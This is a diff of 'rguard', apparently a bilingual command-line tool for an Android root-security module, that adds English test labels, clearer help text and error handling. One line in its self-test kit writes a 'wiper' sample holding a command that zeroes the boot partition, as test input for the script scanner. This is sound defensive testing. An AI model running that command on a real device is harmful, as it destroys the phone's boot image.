-    *) add "[THÔNG TIN] Tường lửa theo app: chưa chặn app nào (app Root Guard > Tường lửa, hoặc rguard fw block <gói>)" "[INFO] Per-app firewall: no apps blocked (Root Guard app > Firewall, or rguard fw block <package>)";;
+    *) add "[THÔNG TIN] Tường lửa theo app: chưa chặn app nào (app > Cài đặt > Công cụ > Tường lửa, hoặc rguard fw block <gói>)" "[INFO] Per-app firewall: no apps blocked (app > Settings > Tools > Firewall, or rguard fw block <package>)";;
   esac
 }
 # rguard test fw: dùng uid giả không thuộc app nào (19999), không đụng app thật; dọn sạch sau khi thử
@@ -3068,7 +3136,7 @@ test_chucnang() {
   fc_ "rguard lang get" '^(vi|en)$' sh "$R_" lang get
   fc_ "rguard check" '== Root Guard:' sh "$R_" check
   printf '#!/system/bin/sh\necho xin chao\n' > "$RG_DATA/.cn_clean.sh"
-  fc_ "rguard scan (script sạch)" 'Kết luận|Verdict' sh "$R_" scan "$RG_DATA/.cn_clean.sh"; rm -f "$RG_DATA/.cn_clean.sh"
+  fc_ "$(M "rguard scan (script sạch)" "rguard scan (clean script)")" 'Kết luận|Verdict' sh "$R_" scan "$RG_DATA/.cn_clean.sh"; rm -f "$RG_DATA/.cn_clean.sh"
   fc_ "rguard kpm" 'RootGuardK' sh "$R_" kpm
   fc_ "rguard kpm log" '^(mode|loghead|counts) ' sh "$R_" kpm log
   fc_ "rguard sugate info" '^sugate ' sh "$R_" sugate info
@@ -3080,27 +3148,27 @@ test_chucnang() {
   b_=$(ls -d /data/user/0/$APP_PKG/files/rg.* 2>/dev/null | tail -n 1)
   fc_ "rguard app sync" '.' sh -c "sh '$R_' app sync; echo x"
   a_=$(ls -d /data/user/0/$APP_PKG/files/rg.* 2>/dev/null | tail -n 1)
-  [ -d "/data/user/0/$APP_PKG" ] && fe_ "app nhận trạng thái mới (files/rg.*)" '[ -n "$a_" ] && [ "$a_" != "$b_" ] && [ -s "$a_/gate.txt" ]'
-  for b in rgpin rgsut rgsplash; do fe_ "công cụ bin/$b chạy được" "[ -x '$RG_MOD/bin/$b' ]"; done
-  fe_ "luật quét (rules.txt)" "[ \$(grep -c '|' '$RG_MOD/bin/rules.txt' 2>/dev/null) -gt 20 ]"
-  fc_ "rguard rules (phương thức bảo mật)" 'Luật gốc|Built-in' sh "$R_" rules
+  [ -d "/data/user/0/$APP_PKG" ] && fe_ "$(M "app nhận trạng thái mới (files/rg.*)" "app receives fresh status (files/rg.*)")" '[ -n "$a_" ] && [ "$a_" != "$b_" ] && [ -s "$a_/gate.txt" ]'
+  for b in rgpin rgsut rgsplash; do fe_ "$(M "công cụ bin/$b chạy được" "tool bin/$b is executable")" "[ -x '$RG_MOD/bin/$b' ]"; done
+  fe_ "$(M "luật quét (rules.txt)" "scan rules (rules.txt)")" "[ \$(grep -c '|' '$RG_MOD/bin/rules.txt' 2>/dev/null) -gt 20 ]"
+  fc_ "$(M "rguard rules (phương thức bảo mật)" "rguard rules (security methods)")" 'Luật gốc|Built-in' sh "$R_" rules
   fc_ "rguard privacy (camera/micro)" 'CAMERA' sh "$R_" privacy
-  fc_ "rguard av (quét virus)" 'scanner|Scanner|quét virus|Bộ quét' sh "$R_" av
+  fc_ "$(M "rguard av (quét virus)" "rguard av (virus scan)")" 'scanner|Scanner|quét virus|Bộ quét' sh "$R_" av
   # đích quét phải là "tên<TAB>đường dẫn có thật" (từng hỏng trên mksh: mọi lần quét không soát tệp nào mà vẫn báo sạch)
   ( av_targets "$APP_PKG"; av_targets user | head -n 3 ) > "$RG_DATA/.cn_t" 2>/dev/null
   tb_=$(awk -F'\t' '{print $2}' "$RG_DATA/.cn_t" | while IFS= read -r a2_; do [ -f "$a2_" ] || echo x; done)
-  fe_ "quét virus: danh sách tệp sẽ quét đúng đường dẫn" '[ -s "$RG_DATA/.cn_t" ] && [ -z "$tb_" ]'; rm -f "$RG_DATA/.cn_t"
-  [ "$(cm_mode)" = off ] || fe_ "giám sát camera/micro đang chạy (chế độ $(cm_mode))" 'pid_is "$(cat "$CM_D/pid" 2>/dev/null)" privacy'
+  fe_ "$(M "quét virus: danh sách tệp sẽ quét đúng đường dẫn" "virus scan: the list of files to scan has valid paths")" '[ -s "$RG_DATA/.cn_t" ] && [ -z "$tb_" ]'; rm -f "$RG_DATA/.cn_t"
+  [ "$(cm_mode)" = off ] || fe_ "$(M "giám sát camera/micro đang chạy" "camera/mic monitor is running") ($(cm_mode))" 'pid_is "$(cat "$CM_D/pid" 2>/dev/null)" privacy'
   printf 'x' > "$RG_DATA/.cn_mi.txt"
-  fc_ "rguard modinstall từ chối tệp không phải zip" 'zip' sh "$R_" modinstall "$RG_DATA/.cn_mi.txt"; rm -f "$RG_DATA/.cn_mi.txt"
-  fe_ "kiểm quyền cài app ngoài (appops)" 'cmd appops query-op REQUEST_INSTALL_PACKAGES allow >/dev/null 2>&1'
-  fe_ "WebUI là trang cứu hộ (không nhận PIN)" "! grep -qiE 'sugate (setpin|pin |totp-new)|execSecret' '$RG_MOD/webroot/index.html'"
-  fe_ "chữ ký app Root Guard = bản chính thức ($(app_sig_now))" '[ "$(app_sig_now)" = "$RG_APP_SIG" ]'
-  m_t=$(rl_merged); fe_ "luật quét gộp (gốc + tải thêm) đủ" "[ \$(grep -c '^[123]|' '$m_t') -ge \$(grep -c '^[123]|' '$RULES') ]"; [ "$m_t" = "$RULES" ] || rm -f "$m_t"
+  fc_ "$(M "rguard modinstall từ chối tệp không phải zip" "rguard modinstall refuses non-zip files")" 'zip' sh "$R_" modinstall "$RG_DATA/.cn_mi.txt"; rm -f "$RG_DATA/.cn_mi.txt"
+  fe_ "$(M "kiểm quyền cài app ngoài (appops)" "install-unknown-apps check (appops)")" 'cmd appops query-op REQUEST_INSTALL_PACKAGES allow >/dev/null 2>&1'
+  fe_ "$(M "WebUI là trang cứu hộ (không nhận PIN)" "WebUI is the rescue page (takes no PIN)")" "! grep -qiE 'sugate (setpin|pin |totp-new)|execSecret' '$RG_MOD/webroot/index.html'"
+  fe_ "$(M "chữ ký app Root Guard = bản chính thức" "Root Guard app signature = official build") ($(app_sig_now))" '[ "$(app_sig_now)" = "$RG_APP_SIG" ]'
+  m_t=$(rl_merged); fe_ "$(M "luật quét gộp (gốc + tải thêm) đủ" "merged scan rules (built-in + downloaded) complete")" "[ \$(grep -c '^[123]|' '$m_t') -ge \$(grep -c '^[123]|' '$RULES') ]"; [ "$m_t" = "$RULES" ] || rm -f "$m_t"
   fe_ "WebUI (webroot/index.html)" "[ -s '$RG_MOD/webroot/index.html' ]"
-  fe_ "thư mục dữ liệu ghi được" "( : > '$RG_DATA/.cn_w' ) 2>/dev/null && rm -f '$RG_DATA/.cn_w'"
-  [ -e "$RG_DATA/term/bin/bash" ] && fe_ "shell root của app (rguard term)" "'$RG_DATA/term/bin/bash' -c 'exit 0'"
-  fe_ "gửi thông báo (cmd notification)" "cmd notification help >/dev/null 2>&1 || command -v cmd >/dev/null"
+  fe_ "$(M "thư mục dữ liệu ghi được" "data folder is writable")" "( : > '$RG_DATA/.cn_w' ) 2>/dev/null && rm -f '$RG_DATA/.cn_w'"
+  [ -e "$RG_DATA/term/bin/bash" ] && fe_ "$(M "shell root của app (rguard term)" "app root shell (rguard term)")" "'$RG_DATA/term/bin/bash' -c 'exit 0'"
+  fe_ "$(M "gửi thông báo (cmd notification)" "sending notifications (cmd notification)")" "cmd notification help >/dev/null 2>&1 || command -v cmd >/dev/null"
   fs_() { say "[BỎ QUA] $1" "[SKIP] $2"; }
   ck_=$(kpm_dump)
   # bảo vệ bộ nhớ: số app trong tệp cấu hình = số app RootGuardK đang giữ
@@ -3139,9 +3207,11 @@ cmd_test() {
     su) test_su; return;;
     sugate) test_sugate; return;;
     protect) tb_run test_protect; return;;
-    canhbao) test_canhbao; return;;
+    canhbao|warnings) test_canhbao; return;;
     fw) test_fw; return;;
     chucnang|basic) shift; test_chucnang "$@"; return;;
+    ''|module) ;;
+    *) say "Không có bài thử: $1. Dùng: rguard test [module|chucnang|kpm|canhbao|su|sugate|protect|fw|redteam|boot]" "No such test: $1. Usage: rguard test [module|basic|kpm|warnings|su|sugate|protect|fw|redteam|boot]"; return 1;;
   esac
   T="$RG_DATA/testkit"; rm -rf "$T"; mkdir -p "$T"
   mk_sample "$T/wiper" rg_test_wiper "Mau: pha may" customize.sh 'dd if=/dev/zero of=/dev/block/by-name/boot
@@ -3250,7 +3320,7 @@ cmd_rules() {
     say "== Phương thức bảo mật (luật quét) ==" "== Security methods (scan rules) =="
     say "  Luật gốc trong module: $(grep -c '^[123]|' "$RULES" 2>/dev/null)" "  Built-in module rules: $(grep -c '^[123]|' "$RULES" 2>/dev/null)"
     if [ -n "$t_" ]; then say "  Luật tải thêm: $(rl_extra) (bản $t_)" "  Downloaded extra rules: $(rl_extra) (release $t_)"
-    else say "  Luật tải thêm: chưa có. Cập nhật: rguard rules update (hoặc nút trong app > Quét)" "  Downloaded extra rules: none. Update: rguard rules update (or the button in app > Scan)"; fi
+    else say "  Luật tải thêm: chưa có. Cập nhật: rguard rules update (hoặc nút trong app > Kiểm tra)" "  Downloaded extra rules: none. Update: rguard rules update (or the button in app > Check)"; fi
     return 0
   fi
   [ "$(id -u)" = 0 ] || { say "Cần quyền root: chạy trong terminal của app (cổng root mở) hoặc sudo rguard rules update" "Needs root: run it in the app terminal (root gate open) or sudo rguard rules update"; echo "RULES_ERROR root"; return 1; }
@@ -3310,7 +3380,7 @@ pk_prep() {
 pk_lock() {
   if ! mkdir "$PKG_D/.lock" 2>/dev/null; then
     p_=$(cat "$PKG_D/.lock/pid" 2>/dev/null)
-    if [ -n "$p_" ] && kill -0 "$p_" 2>/dev/null; then say "Một lệnh rguard pkg khác đang chạy (pid $p_) - chờ nó xong." "Another rguard pkg command is running (pid $p_) - wait for it."; return 1; fi
+    if pid_is "$p_" "pkg"; then say "Một lệnh rguard pkg khác đang chạy (pid $p_) - chờ nó xong." "Another rguard pkg command is running (pid $p_) - wait for it."; return 1; fi
     rm -rf "${PKG_D:?}/.lock"; mkdir "$PKG_D/.lock" || return 1
   fi
   echo $$ > "$PKG_D/.lock/pid"
@@ -3572,7 +3642,7 @@ Cài module
   rguard scan <file.sh>     Quét một script trước khi chạy
   rguard run <file.sh> [...] Quét rồi mới chạy (nguy hiểm thì hỏi lại trước)
   rguard update            Kiểm tra bản mới của module, RootGuardK, app trên GitHub
-  rguard update install [all|module|kpm|app]  Tải, đối chiếu SHA256, cài (module/KPM cần maint; không tự khởi động lại)
+  rguard update install [all|module|kpm|app]  Tải, đối chiếu SHA256, cài (module/KPM cần maint; hỏi trước khi khởi động lại)
   rguard update off|on      Tắt/bật nút nhắc cập nhật trong APatch (không bao giờ tự cài)
   rguard notify test        Gửi một thông báo thử
   rguard watch on|off       Kiểm tra lại khi mở màn hình (tối đa mỗi 3 giờ; mặc định TẮT)
@@ -3585,7 +3655,7 @@ Cài module
   rguard rules [check|update] Phương thức bảo mật: xem / cập nhật luật quét (release rules-v*)
   rguard privacy [mode now|change|off|allow|revoke <gói>] Giám sát camera/micro
   rguard alerts [level relaxed|balanced|strict] Mức giám sát (thông báo)
-  rguard av [update|scan [user|all|<gói>|<tệp>]|test] Quét virus (thử nghiệm)
+  rguard av [update|scan [user|all|files|<gói>…|<tệp>…]|stop|last|test|watch on|off|clamav install]  Quét virus (thử nghiệm)
   rguard app stop|disable|enable|uninstall|uninstall-user|restore|clear <gói>  Quản lý app (gói lõi cần -f)
   rguard app quarantine|unquarantine <gói>  Cách ly: treo + thu hồi quyền (+ chặn mạng nếu có tường lửa)
   rguard app perms <gói> | grant|revoke <gói> <quyền> | appop <gói> <OP> allow|ignore  Quyền của app
@@ -3611,8 +3681,8 @@ Cổng root có mật khẩu (Termux, adb shell)
   rguard fw block|allow <gói|uid>   Chặn / cho lại mạng (Wi-Fi + di động) của một app
   rguard fw quarantine-net <gói>    Cách ly mạng: chặn và buộc dừng app
   rguard fw on|off          Bật / tắt tường lửa (giữ danh sách); rguard test fw: tự kiểm
-  Hoặc mở cổng bằng WebUI: APatch > APModule > chạm vào thẻ Root Guard
-  Mở cổng: APatch > KPModule > RootGuardK > Control: su <PIN> [phút]
+  Mở cổng: app Root Guard > Trang chủ > Mở bằng PIN
+  Không có app: APatch > KPModule > RootGuardK > Control: su <PIN> [phút]
 
 RootGuardK (kernel)         -> xem chi tiết: rguard help kpm
   rguard kpm [log|park|restore]
@@ -3698,7 +3768,7 @@ Installing modules
   rguard scan <file.sh>     Scan a script before running it
   rguard run <file.sh> [...] Scan, then run (asks again if dangerous)
   rguard update            Check GitHub for new module, RootGuardK and app versions
-  rguard update install [all|module|kpm|app]  Download, verify SHA256, install (module/KPM need maint; never reboots)
+  rguard update install [all|module|kpm|app]  Download, verify SHA256, install (module/KPM need maint; asks before rebooting)
   rguard update off|on      Turn the update reminder in APatch off/on (never installs by itself)
   rguard notify test        Send a test notification
   rguard watch on|off       Re-check when the screen turns on (at most every 3 hours; default OFF)
@@ -3711,7 +3781,7 @@ Installing modules
   rguard rules [check|update] Security methods: show / update scan rules (rules-v* releases)
   rguard privacy [mode now|change|off|allow|revoke <pkg>] Camera/mic monitor
   rguard alerts [level relaxed|balanced|strict] Monitoring level (alerts)
-  rguard av [update|scan [user|all|<pkg>|<file>]|test] Virus scan (experimental)
+  rguard av [update|scan [user|all|files|<pkg>…|<file>…]|stop|last|test|watch on|off|clamav install]  Virus scan (experimental)
   rguard app stop|disable|enable|uninstall|uninstall-user|restore|clear <package>  Manage apps (core packages need -f)
   rguard app quarantine|unquarantine <package>  Quarantine: suspend + revoke permissions (+ block network with a firewall)
   rguard app perms <package> | grant|revoke <package> <perm> | appop <package> <OP> allow|ignore  App permissions
@@ -3737,8 +3807,8 @@ Password-protected root gate (Termux, adb shell)
   rguard fw block|allow <package|uid>   Block / restore network (Wi-Fi + mobile) for one app
   rguard fw quarantine-net <package>    Network quarantine: block and force-stop the app
   rguard fw on|off          Turn the firewall on / off (list kept); rguard test fw: self-test
-  Or open the gate in the WebUI: APatch > APModule > tap the Root Guard card
-  Open the gate: APatch > KPModule > RootGuardK > Control: su <PIN> [minutes]
+  Open the gate: Root Guard app > Home > Open with PIN
+  Without the app: APatch > KPModule > RootGuardK > Control: su <PIN> [minutes]
 
 RootGuardK (kernel)         -> details: rguard help kpm
   rguard kpm [log|park|restore]
@@ -3808,6 +3878,7 @@ case "$1" in
   bl) shift; cmd_bl "$1";;
   strict) shift; case "$1" in on|off) need_maint || exit 1;; esac; case "$1" in on) touch "$RG_DATA/strict"; say "Đã BẬT chế độ nghiêm ngặt: mọi bản cập nhật module sẽ bị giữ lại (tắt) chờ bạn duyệt." "Strict mode ON: every module update will be held (disabled) until you approve it.";; off) rm -f "$RG_DATA/strict"; say "Đã tắt chế độ nghiêm ngặt." "Strict mode turned off.";; *) [ -f "$RG_DATA/strict" ] && say "Nghiêm ngặt: BẬT" "Strict: ON" || say "Nghiêm ngặt: TẮT" "Strict: OFF";; esac;;
   test) shift; cmd_test "$@";;
-  help) shift; usage "$1";;
-  *) usage;;
+  help|-h|--help) shift; usage "$1";;
+  '') usage;;
+  *) say "Không có lệnh: rguard $1 (xem: rguard help)" "No such command: rguard $1 (see: rguard help)" >&2; exit 1;;
 esac
